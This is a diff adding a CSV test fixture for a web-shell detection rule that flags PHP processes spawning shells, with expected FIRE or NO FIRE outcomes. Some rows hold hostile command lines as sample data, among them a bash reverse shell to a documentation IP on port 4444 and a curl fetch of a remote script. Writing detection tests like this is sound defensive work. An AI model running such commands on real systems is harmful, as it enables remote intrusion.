@@ -1,0 +1,13 @@
+case_id,TimeGenerated,ComputerName,ParentImage,Image,CommandLine,expected,notes
+P01,2026-10-26T14:00:10Z,web-01,/usr/sbin/php-fpm,/bin/sh,/bin/sh -c id,FIRE,Rule 3: php-fpm spawns a shell
+P02,2026-10-26T14:01:10Z,web-01,/usr/sbin/php-fpm8.3,/usr/bin/curl,curl -s http://198.51.100.7/x.sh,FIRE,Rule 3: versioned php-fpm binary (contains match) spawns curl
+P03,2026-10-26T14:02:10Z,web-01,/usr/local/lsws/fcgi-bin/lsphp8.2,/usr/bin/python3,python3 -c import socket,FIRE,Rule 3: LiteSpeed lsphp spawns python3
+P04,2026-10-26T14:03:10Z,web-01,/usr/bin/frankenphp,/usr/bin/php8.3,php8.3 -r echo 1;,FIRE,Rule 3: FrankenPHP spawns the PHP CLI (regex branch)
+P05,2026-10-26T14:04:10Z,web-01,/usr/sbin/apache2,/bin/bash,bash -i >& /dev/tcp/198.51.100.9/4444 0>&1,FIRE,Rule 3: mod_php parent with reverse shell command line
+P06,2026-10-26T14:05:10Z,web-01,/usr/bin/php-cgi,/usr/bin/whoami,whoami,FIRE,Rule 3: php-cgi spawns a recon tool
+P07,2026-10-26T14:06:10Z,web-01,/usr/sbin/php-fpm,/usr/sbin/sendmail,/usr/sbin/sendmail -t -i,NO FIRE,Legitimate mail sending from the worker
+P08,2026-10-26T14:07:10Z,web-01,/usr/sbin/php-fpm,/usr/bin/convert,/usr/bin/convert in.png out.jpg,NO FIRE,Legitimate image conversion (also covered by the filter)
+P09,2026-10-26T14:08:10Z,web-01,/usr/sbin/php-fpm,/usr/bin/ffmpeg,ffmpeg -i in.mp4 out.mp4,NO FIRE,Legitimate media processing (also covered by the filter)
+P10,2026-10-26T14:09:10Z,web-01,/usr/sbin/apache2,/usr/bin/php-cgi,/usr/bin/php-cgi /var/www/html/index.php,NO FIRE,Apache running a normal CGI request: mod_php branch needs a suspicious command line
+P11,2026-10-26T14:10:10Z,web-01,/usr/sbin/nginx,/bin/sh,/bin/sh -c id,NO FIRE,"Shell spawn, but the parent is not a PHP process"
+P12,2026-10-26T14:11:10Z,web-01,/usr/sbin/php-fpm,/bin/sh,/bin/sh -c /usr/lib/sendmail -bs,NO FIRE,Shell child suppressed by the mail filter: documents a known filter trade-off
